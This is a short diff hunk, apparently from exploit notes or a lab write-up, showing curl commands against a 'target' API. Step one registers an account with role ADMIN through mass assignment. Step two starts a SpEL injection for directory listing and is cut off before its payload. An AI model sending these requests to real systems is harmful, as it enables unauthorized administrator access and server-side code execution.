@@ -383,7 +383,7 @@ Handler doesn't filter fields → privilege escalation.
 # Step 1: Register as admin via mass assignment
 curl -X POST http://target/api/register \
   -H "Content-Type: application/json" \
-  -d '{"username":"attacker","password":"pass","email":"<EMAIL-REDACTED>","role":"ADMIN"}'
+  -d '{"username":"attacker","password":"pass","email":"a@b.com","role":"ADMIN"}'
 
 # Step 2: Directory listing via SpEL (java.io.File not blocked)
 curl -X POST http://target/api/admin/preview \
